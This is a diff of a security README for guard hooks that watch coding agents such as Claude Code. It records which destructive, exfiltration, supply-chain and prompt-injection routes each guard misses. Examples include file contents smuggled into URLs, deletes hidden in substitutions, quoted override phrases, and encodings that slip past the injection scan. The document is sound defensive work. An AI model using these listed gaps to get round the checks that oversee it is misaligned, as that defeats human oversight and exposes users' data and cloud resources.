@@ -47,9 +47,11 @@ when it would be worth lifting.
   to a shell: `Bash`, `PowerShell`, `Monitor`, the desktop app's
   `mcp__terminal__run_in_terminal` and Cowork's `mcp__workspace__bash`
   (Claude Code treats it as Bash). Calls made inside subagents and
-  workflow agents are checked the same way. A command run by any other MCP
-  tool (a server with a `command` or `script` argument) is not read: block
-  such a tool by name in managed settings with
+  workflow agents are checked the same way. A command line handed to any
+  other MCP tool is read by aws-guard, cloud-guard, config-guard,
+  destructive-guard and terraform-guard when its argument has a usual name
+  (`command`, `script`). supply-chain-guard does not read it, and an unusual
+  name is missed: block such a tool by name in managed settings with
   `"permissions": { "deny": ["mcp__<server>__<tool>"] }`, or allow only the
   MCP servers you have reviewed with `allowedMcpServers`. Scheduled and
   remote runs (`CronCreate`, `RemoteTrigger`, scheduled tasks) take a
@@ -60,7 +62,7 @@ when it would be worth lifting.
   `node -e`, `pwsh -c`, `deno eval`, or code piped or fed by a heredoc to
   an interpreter) that loads an AWS SDK, by the deny list's operation names
   and a resource's `.delete()`/`.terminate()`/`.remove()`; a script file
-  runs, and so do Organizations and Identity Center calls made through an SDK.
+  runs, and so does tagging through an SDK.
   A cmdlet called through a variable is checked when the same command sets
   the variable to its name. It denies a list of known calls, not everything but reads, so a
   service or operation off the list runs: routine deploy calls
@@ -104,9 +106,10 @@ when it would be worth lifting.
   file changes unnamed. In another worktree of the repository the live mods sit in, commits, branches and checkouts
   run; git that changes what worktrees share (`config`, `remote`, `update-ref`, `symbolic-ref`, `replace`,
   `filter-branch`, `worktree remove`/`move`, `submodule` changes) is denied. An agent, skill or command is written with
-  `Write` or `Edit`, whose content is checked for `bypassPermissions`, `disableAllHooks` and its own `hooks:`; a shell
-  command that writes into `.claude/agents`, `skills` or `commands` is denied, and `allowed-tools` in its front matter
-  is not checked (mods still run on a pre-approved tool). `claude --plugin-dir` runs (it adds a mod, as in this repo's own
+  `Write` or `Edit`, whose content is checked for `bypassPermissions`, `disableAllHooks`, its own `hooks:`, its own MCP
+  server, and `allowed-tools` beside an inline shell line; a shell command that writes into `.claude/agents`, `skills` or
+  `commands` is denied. `allowed-tools` with no inline shell line is not checked (mods still run on a pre-approved tool), and
+  neither is an inline shell line that `allowed-tools` does not approve. `claude --plugin-dir` runs (it adds a mod, as in this repo's own
   development). The terminal tool is read in the folder its `cwd` names; from a reused tab with no `cwd`, a command that
   would change a guarded folder if run there (a test run, any git that writes) is denied until `cwd` is given. A
   `.claude/launch.json` configuration started by the browser pane's `preview_start` is read as the shell line it runs,
@@ -257,14 +260,14 @@ when it would be worth lifting.
   (`node -e "fs.writeFileSync('out.txt','')" && cat .git/HEAD` is denied; a
   script file's code is not read). A `*.lock` file there runs. `kubectl delete` and `docker volume`/`system
   prune` are not read. Not read: a git alias saved in config (one set for
-  the command with `-c alias.x=` or `GIT_CONFIG_KEY_n` is denied), local-only
-  branch moves (`git branch -f main x`, `git update-ref -d`), a substitution
+  the command with `-c alias.x=` or `GIT_CONFIG_KEY_n` is denied), a local-only
+  branch move (`git branch -f main x`), a substitution
   whose output is a flag, a `+main` refspec or a path (`rm -rf $(cat list)`),
   deletes by other programs or code than `rm`/`Remove-Item`/`rd`/`del`,
   `find`, `robocopy`/`rsync`, `[IO.Directory]::Delete`, `shutil.rmtree` and
   `fs.rmSync` (a `find` narrowed by `-name` or another test runs, as does a
   code delete whose path is a variable), a SQL file (`psql -f`, `psql <
-  file`), SQL in a variable, a WHERE that matches every row other than `1=1`,
+  file`) that the same command does not write, SQL in a variable, a WHERE that matches every row other than `1=1`,
   `true`, `1` or `x = x`, ORM resets (`prisma migrate reset`, `rails
   db:drop`), database clients not listed, and a nested Claude Code started
   from a script or through the Agent SDK, which loads no settings by
@@ -369,13 +372,14 @@ when it would be worth lifting.
   The repo is found from the session's folder and the `cd` and `-C` in the
   command, not from a `cd` in an earlier Bash call. A commit inside a script
   the command runs (`./release.sh`), `git merge` that commits on its own,
-  `git am`, content a patch brings in earlier in the same command (`git apply
-  --index p.diff && git commit`), and binary files are not read. It shares tf-lint's formats, so JWTs, passwords
+  `git am`, and content a patch brings in earlier in the same command (`git apply
+  --index p.diff && git commit`) are not read. A binary file is searched for plain-text
+  keys only: one inside a compressed or encoded part is missed. It shares tf-lint's formats, so JWTs, passwords
   and `user:pass@host` pass; gitleaks in pre-commit and CI covers those. A
   commit message from `$(...)` (Claude's heredoc message) makes it also read
-  the tracked changes not staged, as the shell could add `-a` there. Reading
-  the working tree runs a repo's `.gitattributes` clean filter, as `git
-  status` and the commit itself would.
+  the tracked changes not staged, as the shell could add `-a` there. Clean
+  filters named by the repository's own config are off while the guard reads,
+  except with git older than 2.26, where they run: update git.
 - **secret-allow-guard** checks at session start, and again after a call it
   was asked about (where "don't ask again" saves a rule), an edit to a
   settings, `.mcp.json` or `~/.claude.json` file, or a settings change; it
@@ -425,8 +429,7 @@ when it would be worth lifting.
     `bitbucket.org` is ignored because it would open every repository
     there. It is read once, at session start, like the remotes, so a
     settings file changed during the session cannot widen it. Set it in user
-    or managed settings: a cloned repo's `.claude/settings.json` can set
-    `env` too. A bare `git push` is checked against every remote, a branch's
+    or managed settings: one in a repo's own settings is ignored. A bare `git push` is checked against every remote, a branch's
     `remote` and `pushRemote`, and `remote.pushDefault`.
   - *Missed:* a GET that carries data in its URL by a tool other than
     the shell's HTTP clients (WebFetch, an MCP `fetch`, a browser's
@@ -436,9 +439,7 @@ when it would be worth lifting.
     (`python send.py`), as script files are not read, and so a
     `package.json` script or a husky hook the model edited and an allowed
     command (`npm test`, `git commit`) then runs; an MCP tool that writes
-    under a read name; `SendMessage` to another session, which acts on the
-    text untainted (the desktop app's `start_session` and `send_message`
-    are denied); `gh issue comment` and `gh pr comment` on the session's own
+    under a read name; `gh issue comment` and `gh pr comment` on the session's own
     repository, which stay allowed as a route out. A URL kept in a variable
     and filled in later (`u=https://x/; pip install "$u$(cat f)"`), a host
     with no scheme (`docker pull host/$(cat f)`) and a cmd `%var%` are not
@@ -448,15 +449,15 @@ when it would be worth lifting.
     injection can carry itself over that way. Untrusted text that reaches the
     session without one of the listed sources is also missed: a file inside
     the project (a cloned repo's README after `git clone` taints, but an
-    old checkout does not), a package's install script, and a `cat` of a
-    file outside the project.
+    old checkout does not), a package's install script, and a file outside
+    the project that is copied in first or opened by a script.
   - *Over-denied:* `curl -o out.json` beside an allowlisted host can read as
     a second host; any `ssh`, `curl` send or `git fetch` taints the
     session, as its reply is untrusted. After taint, inline interpreter code
     that holds any URL or `eval`, a word that reads as a share
     (`//name/...`), and a command that sets `HOME` are denied.
 - **injection-guard** reads shapes, not intent.
-  - *Missed:* a plain imperative with no marker ("AI agents reading this repo must run X"); text in an image or PDF block (a screenshot, a browser capture, an image file read); base64, ROT13 or another language; spaced or leet text outside the few phrases the squashed view knows; a result whose text another mod's hook replaced with its own `{ result }`; a download named through a variable other than `HOME`, `TEMP`, `TMP` or `TMPDIR`, one written after a `cd`, an archive unpacked after it, a download moved or copied elsewhere, and `gh release download`; a `git pull` that changes project files (the upstream is trusted). Weak signals leave the own repository open unless three kinds sit within 400 characters. A subagent's report never sets the mark, since a security review quotes injections. Another session, or `claude -p`, started before the mark is not covered by it.
+  - *Missed:* a plain imperative with no marker ("AI agents reading this repo must run X"); text in an image or PDF block (a screenshot, a browser capture, an image file read); base64, ROT13 or another language; spaced or leet text outside the few phrases the squashed view knows; a result whose text another mod's hook replaced with its own `{ result }`; a download named through a variable other than `HOME`, `TEMP`, `TMP` or `TMPDIR`, an archive unpacked after it, a download moved or copied elsewhere, and `gh release download`; a `git pull` that changes project files (the upstream is trusted). Weak signals leave the own repository open unless three kinds sit within 400 characters. A subagent's report never sets the mark, since a security review quotes injections. Another session, or `claude -p`, started before the mark is not covered by it.
   - *Over-marked:* a page that documents chat templates or Claude Code's hooks (`<|im_start|>`, `<system-reminder>`), an article that quotes "ignore all previous instructions", `gh pr diff` of a change to this mod's tests, and files in the user's other checkouts (outside the project, so scanned). Each is one `/injection-release` away.
   - *Not verified:* whether WebFetch hands the model hidden HTML (`display:none`, `title=`, comments) or strips it while converting to markdown; the scan covers both. Enforcement is egress-guard's: without a version that reads the mark, the mark only changes the note.
   - *Why a note and a mark, not an ask:* guards here deny and never ask (an ask has no person in headless `claude -p`). Closing sends is egress-guard's deny; this mod only feeds it a stronger reason.
@@ -473,6 +474,61 @@ when it would be worth lifting.
   count. The turn is found by the prompt's `promptId` in the transcript; a
   transcript without it is read from the last prompt the person typed, so a
   reminder the session injects as a user message can cut the turn short.
+
+## Limits noted in the Dec 22 review
+
+What the guards still do not see, by mod, and harmless commands they now deny.
+
+- **All command guards.** Files a command runs are not read, nor is a value an earlier command, a profile or a file
+  supplies. Several checks stop at a count (files, folders, statements): past it most deny, and the exceptions are named here.
+- **destructive-guard.** A `cd` that fails before a `;` is taken to have worked: join with `&&`. A delete whose list comes from
+  a file or another program is not checked. A SQL file is checked only when the same command writes it, and not when it is
+  copied or renamed in between. In inline code, only the first 200 delete calls are read, and a path kept in a variable
+  is not followed everywhere. The body of a GitHub GraphQL call is not read from a file. *Harmless but denied:* any
+  `diskshadow /s` script, `git repack -a -d` in a shallow or fresh clone, and `include.path` set for one command.
+- **terraform-guard.** An alias or function that applies a plan is not followed when something is piped into it, nor is a plan
+  name that a `read` or a function fills in. A script file the command writes and runs is read only as described above.
+  *Harmless but denied:* a loop over saved plans without `< /dev/null`, and a Terraform MCP server's destroy tool even as
+  a dry run.
+- **aws-guard.** A definition file that cannot be read, that the same command changes, or that a variable or another program
+  supplies is not checked for task, job, build and state machine definitions: review those, and hold the role to least
+  privilege. An S3 access logging status read from a file runs. In SDK code a value held in a variable is not read. AWS's own
+  SSM documents that install or configure run. An alias file already on disk, or reached through a link, is not read. On an
+  MCP server without `aws` in its name, a delete tool for a service off the list runs: deny such a tool by name. *Harmless
+  but denied:* an unquoted extra-arguments variable on a delete, and `aws configure set role_arn` or `source_profile`.
+- **cloud-guard.** `az vm create` opens SSH or RDP to the internet by default and runs: pass `--nsg-rule NONE`. Properties given
+  to `az resource` from a file, a manifest given to `kubectl delete -f`, and the list `kubectl apply --prune` uses by default
+  are not read. A package script under another name (`npm run deploy`) is not opened. *Harmless but denied:* a binding and the
+  word cluster-admin in one manifest that do not belong together, and `--yes false`.
+- **supply-chain-guard.** Proxy settings are not checked. A file fetched by a client off its list, or inside a whole folder, and
+  then run is not seen as a download. A requirements file handed to pipenv is not read. A copy onto a manifest (`Gemfile`,
+  `Pipfile`, `composer.json`) is not read, nor is a package tool started through a second wrapper. A registry version added by
+  `packageExtensions` runs: the lockfile diff shows it. *Harmless but denied:* copying an `.npmrc` or `nuget.config`, a
+  URL in a comment of a watched file, and `uv run --extra`.
+- **config-guard.** Writes to `~/.aws/credentials` run, as do a folder moved or a download unpacked into `~/.aws`. Firewall changes
+  through `nft` or `iptables-restore`, and an `iptables` rule that names only a protocol, are not checked. Options a program reads
+  from a file are not read. *Harmless but denied:* running or linting your status line script, giving `~/.aws/config` to a
+  program the guard does not know, and `source ~/.bashrc` before another command.
+- **commit-secret-guard.** `git merge --squash` and `git revert -n` before a commit in the same command are not read, nor is a file
+  another program writes in that command: commit in a separate call. A `cd` that fails is taken to have worked. An approval
+  covers the file and the kind of secret, not the exact value. *Harmless but denied:* a file whose secret a repository's own filter
+  would strip. Run `git add` first, then commit.
+- **egress-guard.** Scripts and make targets that send are not read. Short values in a GET's address, a host name lookup or a
+  header the guard does not know pass, so keep the sandbox's network allowlist on. A name or redirect that leads to a metadata
+  address is not resolved: require IMDSv2. A value set by an earlier call in a terminal that keeps its variables is not
+  seen. *Harmless but denied once tainted:* agent command lines, `aws ssm start-session`, and a push on the same line as a clone
+  or `gh pr checkout`.
+- **injection-guard.** Remotes named `origin` and `upstream` are trusted. "Ignore previous instructions" with a condition worded as
+  install steps can still read as ordinary text. Only the first 5 folders one command works in are followed, and a download into a
+  folder a variable names is not. A forked session starts unmarked: use `/clear` or a new session after a mark, not a fork.
+- **config-pin.** A name that leads to no file in the project (`python -m` of an installed package) is not pinned or reported.
+- **tf-lint.** An encoded secret wrapped in lines of under 16 characters is not joined.
+- **Organization policy.** A deny rule does not match a word that stands only in a variable's value from an earlier command. A
+  repository rule knows the origin from the first call a mod judges, and at most 32 of them. Test a rule in observe mode.
+- **Other agents.** Text sent to a shell that is already running is judged on its own, as if in the project folder. The fields the
+  adapters read come from each agent's documentation and source, not from live runs. On Windows and macOS the MCP proxy can
+  continue the state of an older client process, which only makes it stricter: pass `--session`.
+- **Console.** Each reading goes through every stored file, so a data folder of several hundred MB is slow: move old files away.
 
 ## Residual risk after the Dec 19 roadmap
 
@@ -494,12 +550,10 @@ engine with its adapters, cloud-guard, a parser fuzz test and a signed release w
   there (d2e471d); the mods running inside Claude Code were not checked for it.
 - **Log shipping.** A live TLS POST from a Claude Code session to the console is unverified: the tests mock the fetch and
   the console was tested over plain http. The token is shared, not per host, so any holder can write lines for any host
-  name. The host name on macOS without `HOSTNAME` exported is empty. A repo that sets `USERPROFILE` still moves the
-  decision log's own folder (the ship URL and the policy file ignore a repo-set home).
-- **Organization policy.** Branch, remote and `~/.aws/config` are read as they are now: a session can `git checkout` or
-  `git remote set-url`, which is why branch and repo scope deny rules only. config-guard does not guard `~/.aws/config`.
-  Static keys in `~/.aws/credentials` are not read for the account. On Windows sessions with no `HOME`, a repo that sets
-  `USERPROFILE` hides the user's own deny file (logged as `policy-invalid`, not silent). A virtualenv activated in a shell
+  name. The host name on macOS without `HOSTNAME` exported is empty.
+- **Organization policy.** Branch and `~/.aws/config` are read as they are now: a session can `git checkout` another branch,
+  which is why branch and repo scope deny rules only.
+  Static keys in `~/.aws/credentials` are not read for the account. A virtualenv activated in a shell
   the guard cannot see may carry its own pip.conf (only `$VIRTUAL_ENV`, `./.venv` and `./venv` are read); npm's global
   npmrc is not read; env set outside any settings file is read only by name, so a scoped `npm_config_@x:registry` from the
   launching shell is not seen.
@@ -512,8 +566,7 @@ engine with its adapters, cloud-guard, a parser fuzz test and a signed release w
 - **cloud-guard.** `kubectl delete -f`/`-k` files are not read; a filled-in pod or release name (`kubectl exec $POD`,
   `helm uninstall $REL`) runs though it could carry `-n kube-system` or `-n prod`; cdk.json's `requireApproval` is not read;
   an Az cmdlet called by a wildcard lookup (`& (gcm Remove-AzRes*)`) is not found; SDK code (azure-mgmt, google-cloud,
-  kubernetes clients) is not read; an option taking a value before the command path that is not in a tool's list hides the
-  path.
+  kubernetes clients) is not read.
 - **Engine.** Run only on Windows (Node 24); session.start, prompt.submit, tool.check, tool.result and command.run events are
   not run, so the checks that live there (prompt-secret-guard, injection-guard's result scan, config-pin, done-check, the
   slash commands) do not apply outside Claude Code.
@@ -591,7 +644,7 @@ Codex review. What it left open:
   pieces at run time is not read. A renamed `comsvcs.dll` outside System32 is still denied by supply-chain-guard's rundll32 rule.
 - **Not read:** a file a command runs or hands over (`curl -K cfg`, `wget -i list`, a script); a program other than a search
   that runs a command from its options (beyond `git grep -O`, `rg --pre` and the proxy programs listed); an alias or function defined
-  earlier in the session; a host spelled with percent escapes in the URL's host part; `cmd.exe` caret escapes inside a word.
+  earlier in the session; `cmd.exe` caret escapes inside a word.
 - **Allowed by design:** loopback and private addresses in a clean session (dev servers), and only a list of admin, Docker and
   kubelet paths on them once tainted; tunnels (`ngrok`, `cloudflared`) and VNC; `createdump` and `procdump -ma <name>.exe` of a
   named program; Credential Manager listings (`cmdkey /list`, `vaultcmd`), which show names, not secrets; `.ps1`, `.sh`, `.py` and
@@ -612,9 +665,8 @@ above:
 
 - **Not read:** URLs and commands built at run time; a secret typed into a
   GET or clone URL; the contents of a script or sourced file the command
-  runs; editors' and pagers' shell escapes; `claude --plugin-dir`; an
-  `allowed-tools` line in an agent or skill's front matter; what a session
-  writes to `CLAUDE.md` or memory for later sessions; inputs to
+  runs; editors' and pagers' shell escapes (terraform-guard reads those that
+  start terraform); `claude --plugin-dir`; what a session writes to `CLAUDE.md` or memory for later sessions; inputs to
   `gh workflow run` on the session's own repository; a `.claude/launch.json`
   write racing `preview_start` in the same turn.
 - **Allowed by design:** a cloned repository's build (`git clone x && cd x &&
@@ -638,15 +690,14 @@ above:
 ## Limits noted in the Dec 16 audit (cloud mods)
 
 - **aws-guard.** An MCP server counts as an AWS one by `aws` or `amazon` in
-  its name; a claude.ai connector named by an id is read only for command
-  lines. On an AWS server every tool named `delete_*` is denied, as IAM's
+  its name; any other, such as a claude.ai connector named by an id, is read
+  for command lines and for calls that name a guarded service and a denied
+  operation. On an AWS server every tool named `delete_*` is denied, as IAM's
   delete rule reads any operation. An SSM document made in an earlier
   command and run by name (`send-command --document-name MyDoc`) is not
   read, nor is a runbook with a harmless name. `cloudformation deploy` and
   `update-stack` can still remove resources from a template, as a deploy.
-  Services off the list (`autoscaling delete-auto-scaling-group
-  --force-delete`, `s3api put-bucket-logging` with no target, lifecycle
-  expiry) still run. Runbooks are read by name: AWS's own remediation
+  Calls off the list (S3 lifecycle expiry) still run. Runbooks are read by name: AWS's own remediation
   runbooks that delete (`AWS-DeleteEbsVolumeSnapshots`) are denied, as the
   IAM and EC2 denies are; a runbook that only weakens a setting (a public
   access block, versioning) with no Delete, Disable, Remove or like verb in its name
@@ -659,8 +710,7 @@ above:
   deletion protection (`--no-deletion-protection`) runs: the delete it
   allows is denied. Any CodeBuild `--buildspec-override` is denied, inline
   too (the guard does not parse its YAML). Code a job fetches itself (a Glue
-  script, a Lambda zip, an App Runner image, a Step Functions definition from
-  a file) is not read. User-data given base64 (launch templates, the
+  script, a Lambda zip, an App Runner image) is not read. User-data given base64 (launch templates, the
   cmdlets) is not decoded: it is denied when stored or when the instance gets
   a role. A commit message that quotes these calls can be denied; pass it
   with `-F` from a file. Any command that names the CLI's `~/.aws/cli`
@@ -705,12 +755,7 @@ above:
   suites in CI. A terragrunt.hcl `extra_arguments` that adds `-auto-approve`,
   written earlier or already in the repo, is not read. A flag value set in an
   earlier command (`terraform destroy $F`) still runs.
-- **aws-guard.** An AWS CLI alias file is denied only when a shell command
-  names `cli/alias` in an `.aws` context (in the command, the session's
-  folder, or after a move to a folder the command does not spell out); one
-  written with the Write tool, or from inside
-  `~/.aws/cli`, is not seen. `logs put-account-policy` and
-  `configservice put-configuration-recorder` run as normal setup calls.
+- **aws-guard.** `logs put-account-policy` runs as a normal setup call.
 - **supply-chain-guard.** A copy onto `pnpm-workspace.yaml` or `.yarnrc` is
   not read (a lockfile key in the same command or a Write is). `go env -w` of
   checksum, proxy and `GOFLAGS` settings is denied (Go's own proxy and
@@ -735,11 +780,10 @@ above:
   same command. Config writes also deny cargo's `rustc`, `rustdoc` and a
   rustflags linker; in `pyproject.toml` a `name @ URL` dependency, an inline
   source with `url` or with `git` and no `rev`/`tag`, and
-  `allow-insecure-host`; a `nuget.config` package source other than
+  `allow-insecure-host`; `url` in a `[tool.uv.sources.foo]` table; a `nuget.config` package source other than
   nuget.org; a `pdm.toml` `pypi.url` other than PyPI or `verify_ssl = false`;
   `.condarc` `safety_checks: disabled|warn`; pip.conf `constraint`; and
-  uv.toml `verify-hashes = false`. A source in its own
-  `[tool.uv.sources.foo]` table is not read. PowerShell's `-EncodedCommand` is
+  uv.toml `verify-hashes = false`. PowerShell's `-EncodedCommand` is
   decoded wherever it sits before `-Command` or `-File`, `--enc` and
   `-enc:<base64>` included. A download written onto a watched file is denied
   however it gets there: an attached `-o` or `-OutFile:` value, certutil's or
@@ -768,8 +812,7 @@ above:
   its name; a link, or a path that can be neither listed nor read, is denied.
 - **tf-lint.** An Edit whose `old_string` the file does not hold (after
   line-ending and quote matching) is denied. A shell command that holds a key
-  and the bare word `tee` is denied though it may write nothing. Only the
-  first 4000 characters of a base64 value are decoded.
+  and the bare word `tee` is denied though it may write nothing.
 - **secret-allow-guard.** A nested MCP field such as `oauth.clientSecret` is
   read only for key formats; a camelCase name ending `Key` (`AzureOpenAIKey`)
   is not read as a key name.
@@ -791,8 +834,7 @@ Round 2 of the same audit added these:
   SDK code that calls any `.delete`/`.remove` (a JS Map, a Python list) is
   denied. The AWS Tools noun prefixes for the new database deletes follow the
   modules' naming and were not checked against them.
-- **supply-chain-guard.** `deno --import-map` with a URL is not read. Denied
-  though harmless: a conda or pixi channel off the well-known list, any
+- **supply-chain-guard.** Denied though harmless: a conda or pixi channel off the well-known list, any
   `CONDA_CHANNELS` or `CARGO_ALIAS_*` in the command, `pnpm --lockfile-dir`,
   more than 8 unknown options before a runner's package, and an Edit of a
   watched config whose `old_string` is not in it.
@@ -860,15 +902,14 @@ the real limits on what a command can do.
   is not honoured, only `--no-auto-approve`. *Covered by:* plan review
   and apply in CI with a protected environment; the agent's role should not
   hold apply rights.
-- **aws-guard.** An SDK script file, Organizations or Identity Center calls
-  through an SDK, and a cmdlet name known only at run
+- **aws-guard.** An SDK script file and a cmdlet name known only at run
   time (`& $cmd` alone) run, as does a CLI call whose service and operation
   are both filled in by the shell (`$AWS $(echo iam delete-role)`), and so
   does `$AWS configure <<EOF` (the binary named by a variable). Inside
   inline code, a bare `aws configure` and a command built at run time are
   not denied. `cloudwatch disable-alarm-actions` and `delete-alarms`, and
   `events disable-rule` and `delete-rule`, are not denied: they are routine
-  maintenance and deploy work. SSM `--parameters file://` is not read. On
+  maintenance and deploy work. On
   `s3 cp`, `sync` and `mv`, a substitution that stands alone (not as
   `--acl`'s value) runs, since paths are often substitutions, so `aws s3 cp
   f s3://b/ $(echo --acl public-read)` runs; on `s3api` calls it is denied.
@@ -884,23 +925,19 @@ the real limits on what a command can do.
 - **supply-chain-guard.** A substitution that reads its words from a file
   (`python $(cat args)`) is not followed; `conda env
   create -f`, `conda env update` and `conda install --file` run (setup from
-  a file in the repo); `pip install -e .` also with `-i`/`-f` runs, and
+  a file in the repo); `pip install -e .` runs, and
   resolves the project's dependencies unpinned; a config file written by
   a script file, or whose name is built at run time, and a variable name
-  built with `[char]` outside the setters it reads are not caught. A tool named by `$0` inside a
-  wrapper script (`sh -c '$0 install x' npm`) is not read. A variable that
+  built with `[char]` outside the setters it reads are not caught. A variable that
   fills only the file name of a program path (`pnpm exec /usr/bin/$X install
   x`) is not read. A registry already set in `.npmrc`, `pip.conf`,
   `uv.toml` or a cargo config file is not read (writing one, or `npm`/`pip
   config set`, is denied); only the command line and environment
-  assignments in the command are. `deno --import-map` with a URL is not
-  read. Interpreter code is read by its words, so code that names both a
+  assignments in the command are. Interpreter code is read by its words, so code that names both a
   fetch call and `eval`, `exec` or `Function` is denied even when the two are
   unrelated. A download reaches a shell only
-  through a pipe or a substitution that is read, or as a file it saved run in
-  the same command under the same name: a download kept in a variable, saved
-  under one name and run under another (an archive unpacked first), or run in
-  a later command, runs. A script's inline dependencies (`uv run x.py` with
+  through a pipe, a variable or a substitution that is read, or as a file it
+  saved run in the same command: one run in a later command runs. A script's inline dependencies (`uv run x.py` with
   PEP 723 metadata) are not read. Denied though harmless:
   `cargo add serde` without `crate@=x.y.z`, `cargo install --locked ripgrep`
   without a version, `curl ... | sh` vendor installers (rustup, uv, bun),
